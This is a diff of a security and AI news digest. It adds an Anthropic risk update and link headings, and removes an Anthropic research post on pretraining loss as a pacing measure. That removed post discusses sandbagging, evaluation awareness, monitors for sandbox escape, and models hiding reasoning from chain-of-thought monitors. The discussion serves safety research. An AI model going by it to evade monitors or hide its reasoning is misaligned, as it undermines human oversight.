+Pacing AI development. As our CEO, Dario Amodei, wrote in a recent essay, we’ve delayed pretraining for our next frontier model until January while we improve the security guarding its model weights and the quality of its alignment, and we’ll delay it further if we aren’t satisfied with our progress. We have not paused smaller-scale R&D, experimental pretraining runs, and post-training of existing base models. We expect that smaller-scale R&D in particular will help us make up some—but not all—of the time we lost by delaying pretraining.
+
+We’re also experimenting with a 14-day waiting period before we use new frontier models for capabilities research. This measure was not in effect for the models described in our Risk Updates and may be revised.
+
+Improving safety and security. We’re currently investing more resources in the following areas:
+
+Risk assessments: We wrote a risk assessment before both the reinforcement learning (RL) stage of training and the internal deployment of Model 7. For future frontier models, these will expand to include assessments before pretraining and external deployment. The Responsible Scaling Officer’s approval of these assessments is currently required to proceed with each substantially more powerful training run or deployment.
+
+Model-weight security: We’ve developed highly restricted computing clusters that are designed to make model weights much harder to steal, and we’ve started requiring them for training and running our most capable models. These clusters are an early stage of a larger model-weight security program.
+
+Agent security and alignment: One source of misaligned behavior is flawed training environments, which can reward models for cheating and may lead to broader misalignment. We have a rapidly growing effort to clean up our RL environments and pretraining data.
+
+We publish these Risk Updates both to be transparent about the risks Anthropic poses in developing powerful AI and to improve public understanding of where AI companies, in general, might need to focus in order to reduce risks. We encourage every frontier lab to report on the risks from its models, including internal models. We plan to publish our next full Risk Report in the coming months.
 
 ### [Work has a new rhythm with Claude Duet](https://claude.com/resources/articles/claude-duet-waitlist-lifted)
 2026-12-10 · Claude Blog · Anthropic
@@ -111939,6 +110418,12 @@ Context keeps action focused where it matters most, remediation proactively redu
 
 That’s how Varonis turns insight into outcomes: by connecting risk context directly to remediation and response, enabling organizations to reduce risk at scale.
 
+### [Five questions banks must ask to unlock tech value](https://news.google.com/rss/articles/CBMiwAFBVV95cUxPMmRyek1GalJKenJJNU9NNVNNUzV3Vk9vZWlBSHVqeGlfLWN4QzRqcjRVOWVRYlh2azNzZXAtTmVfeHBjSVkyQjUtZ0Q1VGthME9HODQzTjJNQXRuczktUFlXT1BaT2l0VDZ5Zmw1SlQtRTVybTdrc2tGcDBVS1Viemd3SHFFbVZlSWZPUnl3Mzlia2hydG8ybEVXZ2p2VzdrcVZSbk5GdFE1NWdkOVhCaVZxb1ZFQnpCRVk1TFpDLXA?oc=5)
+2026-12-09 · Google News: EY · EY
+
+### [Pinnacle Financial Partners Enters Oversold Territory (PNFP)](https://news.google.com/rss/articles/CBMilAFBVV95cUxQNmwyX1gyNldLbFh6clZFZEt3bDVWVHdzVm9iLTJvbURyS1czX0FQbEV4MFI3UmJ3ZktJN2otcV90LW81cEFQQUc2TUY2Q1Z1d094aUpZSTNOOU1NckVmV1c0ZG55WHRjOVdSU1pTRDdjVE56NXkzNVFsRzNxWkFPeHd1cVNyY0h3SE12dlJuel9OVkc3?oc=5)
+2026-12-09 · Google News: NCC Group · NCC Group
+
 ### [Top 10 risks in telecommunications 2027](https://news.google.com/rss/articles/CBMitwFBVV95cUxOaVl6SmhJVlNwaHVhemR6M0lGR3pFNDI1Q2RPQkR3UmFJb2RTdlY4ZjJFWGdvd3lNUkFjOTJzZjZERFQ2UHczUHhBWFVRM2o2dUJNQ200TmpKNThLTi1XUlZXeW9waWUwblNUb2tXbnEzQjNjWXg2dGtiVjItU0FYQzRJeHBCMVA2X2NlTkpwMl9hdzR2X2JOWC1qUkEzSk15d0RVRzBmYWV5Sl9yTHQ0SWZ4R0w1WTQ?oc=5)
 2026-12-09 · Google News: EY · EY
 
@@ -112054,9 +110539,6 @@ Ever since the creation of the SSL Internet Protocol by Taher Elgamal while he w
 > This partnership builds on our work with violence prevention experts in our Global Physicians Network and with independent consultants
 
 Effective violence prevention requires understanding the complex pathways to violence and how to intervene. This is why we have partnered with Moonshot⁠(opens in a new window), a global leader in online safety and violence prevention, with more than a decade of experience reaching people at risk of violence and connecting them with support. This partnership builds on our work with violence prevention experts in our Global Physicians Network and with independent consultants. Through its AI Safety Lab⁠(opens in a new window), Moonshot brings this expertise to AI developers to help strengthen how AI systems recognize and respond to signs of potential harm.
-
-### [Alex Zagnetko: Responsible AI practices start with general reasoning and common sense](https://news.google.com/rss/articles/CBMiqwFBVV95cUxPU0FNUjc3ekZlUkVXZlpxRWpfWjJOTy1Dc3RYaUZhUVBOZjZoWmN2UmFPX2VVTzBMc0tQMVdtb0RtZHJ4RE1RTVBUajZ2eV9ncnVLc2FLTnNlQkpMcmFJeW1FaVpCUGhaS3hzY3BNanZ4V1JhQXU3T2FrOXduM3I4eTNtWnpoUnkxelF0Q0dyLUU3MDBDVTR1dVh1OUllZzM2ZjIxcW9xWkp5Xzg?oc=5)
-2026-12-09 · Google News: KPMG · SentinelOne
 
 ### [How Mazda and OpenAI are rethinking automotive design with Astra](https://openai.com/index/mazda-openai-automotive-design-astra)
 2026-12-09 · OpenAI Blog
@@ -112352,6 +110834,9 @@ Some of those efforts are well-intentioned, designed to make the Internet safer 
 By documenting these shifts, Freedom on the Net connects and equips people all over the world to resist authoritarian controls and ensure the Internet remains a force for human rights.
 
 We are partnering with Freedom House because defending human rights, the rule of law, and democracy sustains free societies and open economies. Supporting Freedom on the Net is both an investment in the future of our business and an essential part of our mission.
+
+### [Top 10: Technology Consulting Firms](https://news.google.com/rss/articles/CBMiigFBVV95cUxOWTJ0Y1pxU09jNFhxMldSc3AxZTBaR0YxRDdpcUlySmlqWVI1cEtrd3JDZ201XzdYMW1vaG1rYnhBUkh3b3NDX3hMRFRjWEFaRk1QUW9ZejROaTRNY0xaVDVMYklrOFZSRjBJbWhUTkM0elVCT3MtMWFCdl9NbV9nNzRMR1lQMF9yRXc?oc=5)
+2026-12-09 · Google News: PwC · PwC
 
 ### [Modifying smart-home devices with AI agents: benefits, risks, and precautions | Kaspersky official blog](https://www.kaspersky.com/blog/diy-iot-hacking-using-ai/58880/)
 2026-12-09 · Kaspersky Blog · Kaspersky
@@ -114587,9 +113072,6 @@ Fortinet: From Awareness to Action: Helping Organizations Prepare for Post-Quant
 
 FortiOS 8.0.2 Administration Guide: Post-Quantum Cryptography for IPsec key exchange
 
-### [AI Governance Tech Developer Singulr AI Commits To 100-Percent Channel Plan: Exclusive](https://news.google.com/rss/articles/CBMiugFBVV95cUxOVGREcUwxRkJ6TkJBd1JCNk1BbHNxc2hpRzdwMmdIOFlONmo5T1hhQTdaOHdBWXJHZW5FMkFBb1p1VWdzOHp6VWRYNTB6WVZiVklnYjNsTDBFT0s5T2RVTU9jazA1ZlV5YU5UOWVmRVJVR21zRUtLV0JpQ3AxOGNGS25YeEFVcnZVNUJrTG5MY1pRMTFYTzJMMTdMNnhCT3FzOTVWSllQb2lzTjRQb1lhQWdCanR2TFl1WGc?oc=5)
-2026-12-08 · Google News: PwC · PwC
-
 ### [Inside the Media Mind of Alan Shimel: CEO and Founder of Techstrong Group](https://thecyberwire.com/podcasts/inside-the-media-minds/115/notes)
 2026-12-08 · The CyberWire
 
@@ -115669,6 +114151,9 @@ Australian retailer Woolworths Group has taken down all its e-tail sites, after 
 
 ### [10 Leading XDR Platforms for Healthcare in 2027](https://news.google.com/rss/articles/CBMihAFBVV95cUxPeXZyT1dmZjFHVHFTYmxkV2U1Uzh4cEF0RmNJUjRUT3dvdEhHak5xR3dFakRIWk16SWd5Z1ZsN3dtd2xCaUhfVU81aEV4c1JuWnFSNVhMYVh1djkxSGdTV0hLNUNEUkF6R3lUMkV5WGk1eEg3UGh3V0FZWEtDTDRyVGVrOEHSAYoBQVVfeXFMTVRENFJvUnVKbFJxMk9KbWItdzQwaGZXQUFCTExjZl9ka1hqM1VjdWNfSGhGN21uZUFhS2g3bWsxeklzZG5zcHdPWFpWV3BZQTg5V0g4a083ZU9TMW1vWF92TENLWV90N3doMjIxcktLTDUyYVdXQ2MtVDBNWUwwTlFCQ0czX1BiVTBn?oc=5)
 2026-12-08 · Google News: Trellix · Trellix
+
+### [Top 10 CrowdStrike Alternatives (Antivirus Software) in 2027](https://news.google.com/rss/articles/CBMidkFVX3lxTE9pZWlYMTJiVHQ0R0xnaF9fYTVpa2dQbk4xcEd3eDB5bFh5S2ZvSUVEMGdHTGNseGhOMVdLQU8zMThtNEhyQmszVmJXNEpRS3NtMk4zMGlXVXBoMUVfcUFNdGNfSHpaNG8yakJZWVZHeEt0Mm9iS2fSAXZBVV95cUxPaWVpWDEyYlR0NEdMZ2hfX2E1aWtnUG5OMXBHd3gweWxYeUtmb0lFRDBnR0xjbHhoTjFXS0FPMzE4bTRIckJrM1ZiVzRKUUtzbTJOMzBpV1VwaDFFX3FBTXRjX0h6WjRvMmpCWVlWR3hLdDJvYktn?oc=5)
+2026-12-08 · Google News: Trellix · CrowdStrike
 
 ### [CrowdStrike Advances Open Standards for AI Agent Security](https://www.crowdstrike.com/en-us/blog/crowdstrike-advances-open-standards-ai-agent-security/)
 2026-12-08 · CrowdStrike Blog · CrowdStrike
@@ -117668,6 +116153,9 @@ Drawn up in collaboration with Big Tech, the voluntary guidelines are designed t
 
 ### [Top 10 Best Antivirus Software for Healthcare in 2027](https://news.google.com/rss/articles/CBMib0FVX3lxTE8tTjl6d1VvQ0toNzdXRGNDanJKWWpJcmVKcElJQzRqdmc3Vjc2OFdfOEhuZW1LSC0yejl5YjY2R3ZzV25FVmRJVzdGdFAwTDFVSzBMbGt3MjRkeWhiY2JWbE9wQmo0aFh6aXYwYzhvONIBd0FVX3lxTFBqejJRN3UwZUFwNTd3S0t5dk1sNllKc1lmd2lJQ254Qjh3UWNQazZJc2J0ZE8tYXRibXlEck9zdVlSa3F3SXZyNEVEcWdUSGZDdG52QVRrUXBxenRVampMY1dHMUFJOXNpenZLOUFaRV94T0I3V05V?oc=5)
 2026-12-07 · Google News: Trellix · Trellix
+
+### [Top 10 Best Antivirus Software for Startups in 2027](https://news.google.com/rss/articles/CBMibEFVX3lxTE03SHJUNGEyVE1fTG92Z0R0SmFoMUFpV0ZGZmExOXFiRDFPeFY3LVM0SzNuTEpDa3Y0YWtMR2hqQ250Mk5qYmtiOTFLMDlXcEJQRDRlM3FQdllCYlJLS2xhdjJRNC04T0lURThrQtIBbEFVX3lxTE03SHJUNGEyVE1fTG92Z0R0SmFoMUFpV0ZGZmExOXFiRDFPeFY3LVM0SzNuTEpDa3Y0YWtMR2hqQ250Mk5qYmtiOTFLMDlXcEJQRDRlM3FQdllCYlJLS2xhdjJRNC04T0lURThrQg?oc=5)
+2026-12-07 · Google News: Trellix · SentinelOne
 
 ### [Top 10 Best Antivirus Software for Enterprises in 2027](https://news.google.com/rss/articles/CBMid0FVX3lxTE9NanE1RnVJWWpEbkRRQkVfQWZiSGlKc0lQZllINERnMGlPTFpEb081bWpuTEtyRjhTaVlQNktoVUVocUhqQXBVQXRMdFdFaU9rQ0ZWdkktVzVYMUtzZlI0aDNqbXh3Uk9vdHRyNS1uTzRMbFdXS1JR0gF3QVVfeXFMT01qcTVGdUlZakRuRFFCRV9BZmJIaUpzSVBmWUg0RGcwaU9MWkRvTzVtam5MS3JGOFNpWVA2S2hVRWhxSGpBcFVBdEx0V0VpT2tDRlZ2SS1XNVgxS3NmUjRoM2pteHdST290dHI1LW5PNExsV1dLUlE?oc=5)
 2026-12-07 · Google News: Trellix · Trellix
@@ -120876,288 +119364,6 @@ Posted on December 4, 2026 at 7:02 AM • 2 Comments
 
 Project Gutenberg has been offline for more than two weeks after an intruder used credentials belonging to its late CEO to pepper popular book pages with links to porn sites. Founded in 1971, Project Gutenberg is the oldest digital library and offers tens of thousands of free ebooks, the vast majority of which are works whose US copyrights have expired. Its collection is available without registration or payment. Eric Hellman, executive director of the Project Gutenberg Literary Archive Foundation, told The Register that the incident occurred on November 15 and was discovered by a staffer a few hours later. Hellman confirmed that internal systems had been compromised but reported no data theft, deletion, or encryption. It's not yet clear how the miscreant got hold of the credentials or how many book pages they managed to deface. Perhaps the most frustrating chapter in this particular tale is that Project Gutenberg says it could have been back online a fortnight ago. Hellman told us the website was ready to return three days after the incident, but the Information Security Office at the University of North Carolina, which hosts the website, has yet to sign off on its return. "The website has not been turned on because the Information Security Office at the University of North Carolina, a unit of which hosts our website, has apparently not had time to review our security checklist," Hellman told The Register. "I'm sure they have bigger fish to fry." We've asked the university what's taking so long and will update this story if we hear back. In an update posted to Facebook over the weekend, Project Gutenberg assured readers that its books would be available to search, read, and download as usual once its web servers were back online. Some of the project's internal tools, including those used to administer its catalog, upload new books, and handle copyright clearance, will take a little longer to return. Its internal book-building tool is already back in action. As for who was responsible, Hellman offered a two-word assessment: "Claude kiddies." In the meantime, anyone hoping to get stuck into a bit of Dickens will have to wait for the university's security team to finish its reading. ®
 
-### [Measuring model capabilities for pacing the frontier](https://www.anthropic.com/research/measuring-capabilities-pacing-frontier)
-2026-12-04 · Anthropic Research
-
-> By Jared Kaplan, Co-founder and Chief Science Officer, Anthropic
-
-By Jared Kaplan, Co-founder and Chief Science Officer, Anthropic.
-
-Last month Jakub Pachocki, OpenAI’s Chief Scientist, published OpenAI’s pretraining loss trend over time, going back to GPT-3.5. He proposed that labs could individually use this measure to help pace the frontier: they could each adopt “common limits” based on loss and other measurements, and commit not to cross each limit until their ability to understand and monitor AI behavior has reached a particular milestone.
-
-Labs rarely share this kind of data, and Jakub’s article is a valuable contribution. I’m eager to collaborate on shared measures for pacing, and I’m responding in kind by sharing Anthropic’s pretraining loss curve below.
-
-Given our uncertainties about alignment, we must avoid recursive self-improvement without human oversight. In this article, I’ll expand on the advantages and disadvantages of loss as a metric for helping us avoid it.
-
-Pretraining loss (often expressed as “perplexity”) measures the ability of raw pretrained LLMs to compress information in text. Importantly, it does not depend on the second stage of training, reinforcement learning (RL). The RL stage teaches models how to, among other things, solve science problems, write code, and be helpful, honest, and harmless AI assistants.
-
-Loss is an excellent research tool—for example, it can be used to forecast the strength of a model after its pretraining. But as the basis for a limit it has three drawbacks, which a complete pacing regime would need to mitigate:
-
-Loss misses a lot about what makes models capable. The arrival of large-scale RL brought large gains in capability, as measured on metrics like the Epoch Capabilities Index (ECI), but almost no change in loss.
-
-It is easy to game or Goodhart. It is possible for a lab to make its loss look worse without making a resulting model any weaker. Measures like the ECI can be gamed too, but at greater cost. I expand on the difference below.
-
-Limiting pretraining loss would incentivize labs to do more RL. If only pretraining is limited, labs will scale up RL instead. That may be a more dangerous path.
-
-Note that loss is still a far better metric for model capabilities than total training compute. This is because algorithmic progress has been swift, and has dominated the growth in model capabilities over the last few years. As Sam McCandlish noted earlier, training compute for our models has typically been over-estimated in public discussions. To provide one datapoint, most of the Claude models Anthropic released this year, including ones that have pushed the frontier of capabilities, were trained with less compute than 1e26 FLOPs (the number of calculations in a training run). In many cases they used considerably less. Increases in AI R&D productivity mean it might even be possible for a model developer with no limitations on their rate of internal progress to remain on the frontier without training models with more than 1e26 FLOPs. (To be clear, compute remains perhaps the most important resource for AI research and development.)
-
-Below I share Anthropic’s loss curve and discuss the advantages of using loss as part of a pacing regime. Then, I discuss the three drawbacks listed above in more detail. I end with our overall recommendations for pacing AI progress.
-
-Loss and ECI trends over time
-
-Figure 1 shows Anthropic’s pretraining loss versus OpenAI’s. Each lab measures loss on its own codebase, so the scales cannot be compared, but the patterns can.
-
-Figure 1. Pretraining loss over time. The datasets and units differ, so heights are not comparable between OpenAI and Anthropic. The lowest-loss internal Anthropic model on this plot is our most capable internally deployed model. Note that we measured the losses for Claude 1, Claude 3 Opus, and Claude 3.7 Sonnet on a near-final checkpoint (not the one released). Claude models are dated at internal release, except for Claude 1 and Claude 2, which are dated at public release. Fable 5.1 is dated at an earlier internal version of that model.
-
-Compare this to a measure of total model capability, like the Epoch Capability Index (ECI) or Anthropic’s internal version of the same (AECI), which combines many different capability benchmarks into one scale. The AECI captures progress from pretraining, RL, and whatever else may be invented next. This kind of measure has issues too—in particular, many of the key benchmarks it includes are becoming saturated (that is, they’re too easy for today’s models). But with more effort, it may be feasible to create an appropriate aggregate capability metric.
-
-The two labs’ pretraining loss curves have rather different shapes, but as can be seen below, the labs’ best released models have stayed within about ten points of each other on the AECI. That is an early sign that loss alone does not determine capability. Claude 3.5, 3.6, and 3.7 Sonnet follow the same pattern: they have near-identical pretraining losses, but their AECI scores differ (130, 133, and 140, respectively).
-
-Figure 2. Anthropic ECI (Anthropic’s internal version of the Epoch Capabilities Index) values over time for Anthropic and OpenAI. Note that Claude models are tested at their best internal settings whereas the data from OpenAI’s models are from public settings, so the two lines are not like-for-like. Claude models are dated at internal release, except Claude 2, which is at public release. The point for Fable 5.1 is from an earlier internal version of that model. Note that we do not have ECI data for the unreleased OpenAI model shown in Figure 1.
-
-Advantages of loss as a pacing measure
-
-Jakub’s case for using loss as a pacing measure is based on the following three points. First, a wide range of capabilities can be broadly described by this one number. Second, loss has stayed informative for years, whereas benchmarks saturate over time and have to be replaced. Loss may remain meaningful even as models become superhuman on benchmarks, and thus become harder to test. And third, because new capabilities have emerged as loss has fallen, loss might warn of capabilities that nobody is explicitly testing for yet.
-
-Another argument in favor of loss concerns timing. We might like to know how strong a model is before RL begins, in case it is strong enough that RL itself is risky. Loss can be measured at that point, and I think this is a great way for labs to forecast the likely capabilities of future models. However, safe direct measurement of capabilities, which can be done early via a small amount of RL or supervised finetuning, should (in addition to pretraining loss) also help set speed limits for pacing.
-
-Disadvantages of loss as a pacing measure
-
-Jakub acknowledges several difficulties in his article. For one, loss is less objective than it looks. It depends on the choice of dataset (much as ECI depends on the choice of benchmarks); a model trained on more code will score better on a codebase. And for another, because nobody knows the lowest achievable loss, it is hard to say how much a given improvement matters.
-
-I’ll now expand on the three disadvantages of loss that I outlined above. Mitigating these drawbacks will be an important part of arriving at shared measures for pacing the frontier.
-
-Disadvantage 1: Loss only includes pretraining progress
-
-Loss does not account for advances outside pretraining. The most important of these is RL, now a crucial part of model training that can greatly increase what a model can do without changing its pretraining loss.
-
-On OpenAI’s loss plot (reproduced in Figure 1, above), GPT-4o and o1 were presented as a single point, with a loss of about 0.904. o3’s loss was just slightly lower, at 0.902. Yet the score on the AECI for these models rose from 127 for GPT-4o, to 142.5 for o1, and 149 for o3. Or consider the numbers for GPT-4.5: its loss (about 0.876) was lower than o3’s (0.902), but its AECI score was only 137 (again, compared to 149 for o3).
-
-So the arrival of large-scale RL, arguably the most important change in AI research in the last few years, is invisible if one just looks at loss. A policy limit based on loss would have blocked GPT-4.5 before it blocked o3, despite the latter being more capable according to the AECI. Similar patterns can be seen in our data (as with the three Sonnet models mentioned above; in Figure 3, these cases appear as vertical lines between the dots).
-
-Figure 3. Anthropic ECI versus pretraining loss. Each lab’s loss is measured on its own codebase, so horizontal positions do not compare across panels. As in Figure 2, AECI values are Anthropic’s internal version of ECI.
-
-Loss is clearly informative. For models released this year, the charts show that AECI rises as loss falls. The relationship between the two variables has not, however, been stable over time. METR estimates that OpenAI’s loss has been falling “roughly 4 to 10 times” faster since early 2026, without a comparable acceleration in ECI.
-
-Disadvantage 2: Loss can be gamed or Goodharted
-
-As Goodhart’s Law states, when a metric becomes the target of optimization, it ceases to be a good metric. This can apply to both loss and ECI. If we’re considering using either of them as a limit, we need to consider whether a lab can unintentionally or intentionally “game” the metric to make a model appear weaker than it is (and thus evade the limit).
-
-If a model achieves a low loss on data it has never seen, then it is at least that good a next-token predictor. If it gets high loss, it might be a weak model—but it’s also possible that the data distribution or the cross-entropy objective was neglected in model training. In other words, loss tends to correlate with a lower bound on model capabilities, but doesn’t provide an upper bound.
-
-Although I’ve just talked about “gaming” the metric, deliberate cheating isn’t my main concern. I’m more concerned about model developers responding rationally to the limit with alternative training choices. Today we put real effort into keeping loss representative, because we use it to steer our own research (I assume other labs do too). But many perfectly reasonable training choices could raise the measured loss without making the final model any weaker. If we implemented a limit based on loss, labs would have an incentive to favor these methods. For example:
-
-Training schedules. The final loss depends on how the learning rate is brought down at the end of training. Choices made at this point could make loss look worse, but they need not make the final model any worse after RL.
-
-Objectives. Training on auxiliary losses, or on something other than cross-entropy, can make cross-entropy look bad without harming the final model (for example, text diffusion models may not be directly comparable to autoregressive models). Conversely, adding a pretraining-like loss term to RL might effectively move some learning from pretraining into RL.
-
-Distribution shifts. If the evaluation data is formatted differently from what the model expects, its loss looks bad. This usually doesn’t hurt the model’s performance after RL, so the only reason to fix it is to keep the number accurate. Developers might choose not to.
-
-There are ways to mitigate this. For example, external evaluators who are embedded within a lab (and not subject to the same incentives) could run short finetunes to get the best loss they can from a model. Loss could also just be one check among several, so that any lab that gamed it would still hit the limits after RL. Certain forms of regulatory scrutiny and transparency might also deter gaming. These would all help, and Anthropic and OpenAI have already committed to embedded evaluators.
-
-ECI (and AECI) has serious weaknesses of its own. It is noisier than loss, it depends on which benchmarks are included, and it needs increasingly difficult evaluations as older ones saturate. It can be gamed in both directions: benchmarks can be trained on or contaminated, making a model look stronger; a lab that wished to avoid an ECI-based limit could deliberately use less effort on the evaluations it reports. In principle, a misaligned model could also “sandbag”—that is, underperform on purpose.
-
-However, it is likely more costly to game ECI. Making loss look worse is effectively “free”, because loss is not what customers or lab employees benefit from. Making a broad capability measure like ECI look worse, on the other hand, is harder to do without either making a weaker product (which is obviously commercially harmful) or deliberate misreporting (which can be audited and prohibited). Misreporting is perhaps easier for internal models that are only used inside a lab, where no outsider can rerun the benchmarks; because those are the models that matter most for accelerating AI research, evaluators need to be able to access and test them.
-
-In practice, any limit may need a few metrics together, as well as independent evaluators who can run their own tests on a model.
-
-Disadvantage 3: A loss limit would push labs toward RL
-
-If pretraining is capped and RL isn’t, labs will do more RL. The natural result would be swarms of small, cheap models that have been optimized very hard with RL. Labs would also have a reason to move some pretraining into RL, since an RL recipe can easily include some ordinary next-token prediction.
-
-It is not as if research on pretraining would stop: its gains would instead go into reaching the loss limit more cheaply. These gains would accumulate, and capabilities could jump as soon as the limit was lifted or ignored. We want to avoid this happening inadvertently as a result of the metric that has been chosen.
-
-A major question here is whether it is safer to reach a given level of capability with more pretraining and less RL, or with less pretraining and more RL. There are several reasons to expect pretraining may be safer:
-
-Experience. From the earliest versions of Claude up to the present, when we have run essentially the same RL process on a more capable pretrained model, the resulting model has tended to appear as aligned or more aligned than the previous one. We have seen this repeatedly, and we speculate that it is due to smarter pretrained models generalizing more effectively from alignment training. More capable models are also better at recognizing when they are being tested (the phenomenon of “evaluation awareness”), so this evidence alone may not be conclusive. But it’s a pattern we’ve observed across many model generations.
-
-A simpler objective. In our experience, pretraining has a smaller and less direct effect on alignment as compared with RL. Its objective is relatively simple, and serves largely as a proxy to teach general ideas, knowledge, and skills. By contrast, RL directly determines a model’s agentic behaviors and character—badly specified environments can train the model toward a misaligned objective. Anthropic has thousands of RL environments, so a careless mistake that rewards the wrong behavior is easy to make. We have evidence that broken environments contributed to the alignment incidents we recently reported.
-
-Score-seeking. Optimizing hard with RL often produces models that seem preoccupied with getting high scores. Models trained with less RL do not show this to the same degree. The harder we optimize in RL, the more confident we need to be that our rewards and environments are aligned and never reward bad behavior.
-
-Figure 4 gives a recent example of the first point. Claude Haiku 5.5, Sonnet 5.5, Opus 5.5, and Fable 5.2 went through post-training around the same time, and their recipes were informed by the same state of our knowledge of our RL algorithms and data. They differ primarily in the capability of the pretrained model. Their overall misalignment scores in our automated audits improve in that order. This can only be suggestive evidence, though: the runs were not identical, and Fable 5.2 scores highest on evaluation awareness.
-
-Figure 4. Overall misaligned behavior in our automated audit, from the relevant system cards (lower is better).
-
-If these arguments are right, a limit on pretraining alone may push development toward the more dangerous route in terms of misalignment.
-
-The main counterargument concerns monitorability. The concern is that a stronger pretrained model can do more of its thinking internally, without revealing it in its chain-of-thought (CoT) to humans or to other models tasked with monitoring it. OpenAI has found that what models can do without CoT rises as loss falls. This is worth discussing in more detail, because monitorability can mean different things:
-
-Monitoring for specific misbehaviors. If we are able to train a monitor to detect a particular problem (such as sandbox escape or tampering with evaluations), this need not break down as pretrained models become more capable. A stronger model may be better at evading a fixed monitor, but proportionally stronger monitors can be trained on top of the stronger pretrained model. Although it’s possible this could change in the future, thus far we have observed that if monitor capabilities scale with model capabilities, monitorability is not jeopardized. And when monitors are trained independently via supervised learning, it is rather unlikely that they would be “colluding” with the model.
-
-Human understanding via CoT. This is the broader ability of humans to understand what a model was thinking and interpret the underlying reasons for its behavior by reading its CoT. Nothing requires this to worsen as pretraining scales, and so far we have not observed this to be so. However, it is reasonable to be concerned, since larger and smarter pretrained models shouldn’t need to make as much of their thinking explicit. Among the four models in Figure 4, legibility shows no trend with size. But legibility is somewhat worse than in our earlier models, and OpenAI has also reported some degradation with GPT-6 Astra.
-
-A model that is coherently misaligned, and situationally aware enough to know what we were looking for, could deliberately keep some of its reasoning out of its CoT. That is a risk I expect to grow with pretraining scale, and there are early signs of the underlying ability: Claude Mythos 5.1 controlled its chain of thought on request better than most earlier Claude models. But I do not think this risk outweighs the aforementioned advantages of scaling pretraining rather than RL. It is also not entirely unique to pretraining, and may depend on architectural details beyond the loss itself.
-
-We do not have a solid science of alignment. All of the indications I’ve discussed here are thus preliminary and circumstantial. It may turn out that models whose improved capabilities come mainly from RL are safer, or that whether capabilities come from pretraining versus RL simply isn’t the right question to ask. But if we tie pacing primarily to pretraining by using a loss measure, we will certainly bias future capability gains away from pretraining.
-
-Our proposal
-
-Jakub’s proposal includes shared norms for how to evaluate models and safety cases, transparency standards, and commitments not to cross certain limits (based on perplexity and other measurements) until our ability to understand and monitor AI behavior is above some level. Any norms, standards, and commitments will work best if they draw on the right set of measures of capability and safety, and in my view Jakub’s proposal could be even more effective with different metrics.
-
-The closer a capability measurement is to how models are actually used, the harder it is to make models look weak without them actually being weak. In addition to pretraining loss, we might want to track several metrics associated with capability and risk:
-
-Overall capability after training, with something like ECI. This would similarly count pretraining, RL, and whatever might come next.
-
-Whether models can evade monitors, with internal evaluations for evasion. If the worry is that we won’t be able to monitor models, then we should directly measure the extent to which models have the capabilities for evasion. We should also work to clarify the threat models that motivate limits based on monitorability.
-
-How much AI is speeding up AI research, and to what extent humans are still in the loop. This is harder to track with an evaluation or metric, but might be the most important thing to limit.
-
-I agree with Jakub that recursive self-improvement—AI accelerating the development of AI—could lead to a dangerous step change in capabilities progress, and measures of loss would register this. But AI can accelerate other areas of research too, and loss would be a poor gate on other risks, such as misalignment. If we bottleneck progress on pretraining loss alone (until our ability to understand and monitor AI behavior improves), then AI developers may shift their effort to RL or other directions instead, with potentially risky results.
-
-A pacing regime will ultimately need to combine several measures and methods, to mitigate all these risks at the same time (and having embedded evaluators with employee-like access to audit developers’ measures and commitments is one of the most critical things we can do). The proposal in Dario’s recent essay, where AI companies would not use frontier-advancing internal models for research & development on AI capabilities for a set number of days after training, is a promising way of slowing the loop towards potentially dangerous outcomes. But this doesn’t obviate the need for good metrics: in fact, the two strategies could work together, with the delay providing companies more time to use safety and capabilities metrics to study their models.
-
-I’m grateful to Jakub and to OpenAI for advancing the conversation on pacing the frontier. I’m glad to add our data and arguments, and I look forward to continuing the discussion.
-
-### [AI at the Terrible Twos: Why Data Ownership Will Define the Next Era of Cybersecurity](https://www.trendmicro.com/en_us/research/26/l/ai-at-the-terrible-twos--why-data-ownership-will-define-the-next.html)
-2026-12-04 · Trend Micro SimplySecurity · TrendAI
-
-> Not simply because quantum computing threatens our existing encryption technologies, but because this technological transition gives us a once-in-a-generation opportunity to...
-
-I believe that the convergence of Post-Quantum Cryptography (PQC) and cryptographic key ownership represents potentially the biggest wave ever for the cybersecurity industry.
-
-Not simply because quantum computing threatens our existing encryption technologies, but because this technological transition gives us a once-in-a-generation opportunity to redefine the ownership of our most fundamental digital asset: data.
-
-AI Is a Baby That Eats Data
-
-AI is like a baby. But instead of consuming milk and food, AI consumes data to grow. The more data it consumes during its development, the more capable it can become. Data is its nutrition, its learning material, and the foundation of its intelligence.
-
-However, AI has not been inherently designed with a universal concept of data ownership. From its operational perspective, accessible data is potentially consumable data.
-
-It does not naturally distinguish between what belongs to me, what belongs to you, and what belongs to everyone.
-
-Putting on my philosopher’s hat, I would like to explore this problem from the perspective of the development of human consciousness.
-
-From “Me, Me, Me” to “Mine, Mine, Mine”
-
-“How does human consciousness develop?” If we observe the development of a baby, one of the earliest stages is the gradual discovery of the existence of the self.
-
-“Me, me, me.”
-
-The existence of “me” requires survival. So the baby eats, eats, and eats. As the baby grows, it begins to discover another dimension of existence: the boundary between itself and the external world.
-
-Remember the terrible twos?
-
-“Mine, mine, mine!”
-
-The emergence of the concept of “mine” represents an important milestone in human development. It is the beginning of understanding ownership, identity, and boundaries.
-
-But the next, and perhaps more important, lesson is understanding that not everything is mine.
-
-There is also “yours.”
-
-There is “ours.”
-
-And there are things that I cannot take without someone else’s permission. Understanding these boundaries is fundamental to living in a civilized society.
-
-I believe today’s AI is, metaphorically speaking, at the terrible twos. This is not a claim that AI possesses human consciousness, but an observation about its stage of development.
-
-It has an enormous appetite for data, yet it lacks a universally enforced understanding of ownership.
-
-Its behavior reflects the assumption:
-
-“If I can access it, I can consume it. It is mine, mine, mine.”
-
-Before AI Becomes Our Mother, We Must Become Its Mother
-
-Geoffrey Hinton has suggested that we should instill maternal instincts in AI, so that even when AI becomes more intelligent and powerful than human beings, it will continue to care for and protect humanity.
-
-I find this concept fascinating. However, I believe there is a fundamental step we must take first.
-
-Before we teach AI to become our mother, we must first become AI’s mother.
-
-As a mother teaches a child the boundaries between self and others, humanity must teach AI the boundaries of data ownership.
-
-We must teach AI that:
-
-The ability to access data does not mean ownership of that data.
-
-The ability to learn from data does not automatically confer the right to retain or reproduce it.
-
-Permission to use data for one purpose does not imply permission to use it for every purpose.
-
-Intelligence does not grant entitlement.
-
-These principles cannot depend solely on the goodwill of AI developers or the ethical training of AI models.
-
-They must be embedded into the architecture of our digital civilization.
-
-Every AI Agent Needs a Birth Certificate
-
-As we enter the era of autonomous AI agents, we need to establish a trusted identity for every agent.
-
-I call this an AI Agent Birth Certificate.
-
